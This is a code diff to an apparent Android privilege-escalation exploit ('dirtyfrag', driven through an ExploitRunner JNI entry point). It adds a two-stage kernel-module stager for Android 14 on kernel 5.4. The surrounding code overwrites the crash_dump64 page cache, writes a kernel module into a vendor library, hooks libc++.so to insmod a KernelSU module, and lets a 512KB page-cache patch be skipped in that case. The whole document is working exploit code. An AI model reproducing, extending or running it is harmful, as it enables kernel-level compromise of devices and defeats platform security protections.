@@ -69,6 +69,7 @@ static int      g_icv_len;    /* auth truncation in bytes (128-bit → 16) */
 static uint32_t g_seq = 1;   /* monotonically increasing per-write */
 int             g_fast_mode;  /* boot: skip serve window + cleanup */
 int             g_load_kko;   /* run-34: patch KernelSU kko after success */
+static int      g_use_fast_stage; /* two-stage stager loaded; skip 512KB KKO patch */
 volatile int    g_window_close; /* load flow done: close serve window early */
 static volatile int g_foreground; /* Java activity foreground panic guard */
 static volatile int g_kko_live;   /* KKO insmod confirmed by native stage */
@@ -326,6 +327,7 @@ extern char libcxx_data[];
 extern uint32_t libcxx_len;
 extern char libcxx_first_inst_copy[];
 extern uint32_t libcxx_ko_target_off;
+extern uint32_t libcxx_stage_mode_off;
 
 int find_hook_target(const char *lib, const char *sym,
                      uint64_t *hook, uint64_t *payload, uint64_t *payload_limit,
@@ -355,6 +357,8 @@ asm(
     "dirtyfrag_ko_14_5_4_start:\n.incbin \"ko/dirtyfrag-android14-5.4.ko\"\ndirtyfrag_ko_14_5_4_end:\n"
     ".global kko_start\n.global kko_end\n"
     "kko_start:\n.incbin \"kko-kernelsu.ko\"\nkko_end:\n"
+    ".global fast_stage_ko_start\n.global fast_stage_ko_end\n"
+    "fast_stage_ko_start:\n.incbin \"ko/df_fast_stage.ko\"\nfast_stage_ko_end:\n"
 );
 
 asm(
@@ -375,6 +379,7 @@ extern char dirtyfrag_ko_15_5_4_start[], dirtyfrag_ko_15_5_4_end[];
 extern char dirtyfrag_ko_14_5_4_start[], dirtyfrag_ko_14_5_4_end[];
 extern char splice_helper_start[], splice_helper_end[];
 extern char kko_start[], kko_end[];
+extern char fast_stage_ko_start[], fast_stage_ko_end[];
 
 struct KoImage { int android_release, kver_major, kver_minor; const char *start, *end; };
 
@@ -488,9 +493,20 @@ static int patch_ko(struct Reporter *reporter) {
     if (!ko) {
         REPORTLN("unsupported kernel %d.%d android %d", major, minor, andr); return 1;
     }
-    REPORTLN("* ko android%d-%d.%d (%d bytes)",
+    g_use_fast_stage = 0;
+    const char *ko_start_p = ko->start, *ko_end_p = ko->end;
+    const char *ko_desc = "dirtyfrag.ko";
+    if (g_load_kko && andr == 14 && major == 5 && minor == 4 &&
+        fast_stage_ko_end > fast_stage_ko_start) {
+        g_use_fast_stage = 1;
+        ko_start_p = fast_stage_ko_start;
+        ko_end_p = fast_stage_ko_end;
+        ko_desc = "df_fast_stage.ko";
+    }
+    REPORTLN("* ko android%d-%d.%d (%s %d bytes, %s)",
              ko->android_release, ko->kver_major, ko->kver_minor,
-             (int)(ko->end - ko->start));
+             ko_desc, (int)(ko_end_p - ko_start_p),
+             g_use_fast_stage ? "two-stage fast stager" : "legacy single-stage");
 
     /* patch #1: write splicehelper into crash_dump64 page cache.
      * After this, exec'ing kCrashDump runs our splicehelper in crash_dump
@@ -506,7 +522,7 @@ static int patch_ko(struct Reporter *reporter) {
     if (ret) { REPORTLN("patch #1 failed: %d", ret); return ret; }
 
     size_t ko_len_padded;
-    char *ko_buf = pad16(ko->start, (size_t)(ko->end - ko->start), &ko_len_padded);
+    char *ko_buf = pad16(ko_start_p, (size_t)(ko_end_p - ko_start_p), &ko_len_padded);
     if (!ko_buf) return -1;
 
     /* patch #2: write KO into vendor lib via crash_dump bridge.
@@ -527,7 +543,7 @@ static int patch_ko(struct Reporter *reporter) {
 			free(sh2);
 		}
 	}
-    REPORTLN("* patch #2 round %d (%s <- dirtyfrag.ko, %zu bytes)", round, libcxx_ko_target, ko_len_padded);
+    REPORTLN("* patch #2 round %d (%s <- %s, %zu bytes)", round, libcxx_ko_target, ko_desc, ko_len_padded);
     ret = patch_file_cbc(libcxx_ko_target, ko_buf, ko_len_padded, 0, 1, reporter);
     if (ret) REPORTLN("patch #2 failed: %d", ret);
     /* o1s verify: read back via bridge, memcmp against what we wrote */
@@ -868,6 +884,7 @@ Java_df_root_ExploitRunner_nativeRunAll(JNIEnv *env, jclass clz __attribute__((u
     (void)softReboot;
     g_fast_mode = fastMode ? 1 : 0;
     g_load_kko  = loadKko ? 1 : 0;
+    g_use_fast_stage = 0;
     g_window_close = 0;
     g_kko_live = 0;
     g_native_done = 0;
@@ -878,7 +895,7 @@ Java_df_root_ExploitRunner_nativeRunAll(JNIEnv *env, jclass clz __attribute__((u
     int rc = 3;
     if (patch_ko(reporter))
         goto done;
-    if (g_load_kko) {
+    if (g_load_kko && !g_use_fast_stage) {
         int saved_round0 = g_round0_bad;
         int krc = patch_kko(reporter);
         g_round0_bad = saved_round0;
@@ -887,7 +904,13 @@ Java_df_root_ExploitRunner_nativeRunAll(JNIEnv *env, jclass clz __attribute__((u
             put_marker("/data/local/tmp/dfKOF");
             goto done;
         }
+    } else if (g_load_kko && g_use_fast_stage) {
+        REPORTLN("=== KKO: two-stage fast stager active (%zuB carrier, KKO staged %zuB) ===",
+                 (size_t)(fast_stage_ko_end - fast_stage_ko_start),
+                 (size_t)(kko_end - kko_start));
+        REPORTLN("=== KKO: skipping 512KB page-cache patch; hook insmods staged KKO ===");
     }
+    libcxx_data[libcxx_stage_mode_off] = g_use_fast_stage ? 1 : 0;
     if (patch_hook("/system/lib64/libc++.so",
                    "_ZNSt3__113basic_ostreamIcNS_11char_traitsIcEEE6sentryC1ERS3_",
                    libcxx_data, libcxx_len, libcxx_start, libcxx_first_inst_copy,
